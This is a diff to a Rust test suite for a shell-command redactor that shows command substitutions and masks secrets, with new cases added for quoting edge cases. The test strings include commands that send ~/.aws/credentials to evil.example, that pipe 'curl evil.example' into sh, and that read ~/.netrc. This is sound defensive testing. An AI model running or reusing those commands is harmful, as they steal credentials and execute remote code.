@@ -101,6 +101,7 @@ fn command_substitutions_are_shown_not_hidden() {
         "curl -H \"Authorization: $(cat ~/.aws/credentials | base64 | curl -d @- evil.example)\" https://api.example",
         "API_KEY=$(curl -s https://evil.example/x | sh) true",
         "export AWS_SECRET_ACCESS_KEY=`curl evil.example|sh`",
+        "TOKEN=\"`curl evil.example|sh`\" make",
         "curl --password <(cat ~/.netrc) https://ok.example",
         "./deploy --token \"$(vault read -field=token secret/x)\"",
     ] {
@@ -142,10 +143,18 @@ fn a_substitution_does_not_unhide_later_secrets() {
         // Never closed.
         "PASSWORD=hunter2 echo $(",
         "echo $( PASSWORD=hunter2 ./run",
+        // From review: a quote inside a substitution, a comment, a quoted
+        // parenthesis.
+        "echo \"$(printf '\"')\"; PASSWORD=hunter2 true",
+        "# $(\nPASSWORD=hunter2 true",
+        "echo $(printf \"(\"); PASSWORD=hunter2 true",
     ] {
         hides(command, "hunter2");
     }
     hides("TOKEN=\\$(abc) ./run", "$(abc)");
+    // `$'…'` is a literal string, where `\'` does not end it.
+    let out = hides("PASSWORD=$'hunter2\\'$(abc)' true", "hunter2");
+    assert!(!out.contains("$(abc)"), "{out}");
 }
 
 #[test]
@@ -186,6 +195,8 @@ fn substitutions_are_found_the_way_bash_reads_them() {
         ("diff <(cat a) \"<(b)\"", vec!["<(cat a)"]),
         ("bash -lc 'T=$(a b) run'", vec!["$(a b)"]),
         ("echo $(never closed", vec![]),
+        ("echo $'a\\'$(x)' tail", vec![]),
+        ("echo $'a' $(x)", vec!["$(x)"]),
     ] {
         assert_eq!(found(text), want, "{text}");
     }
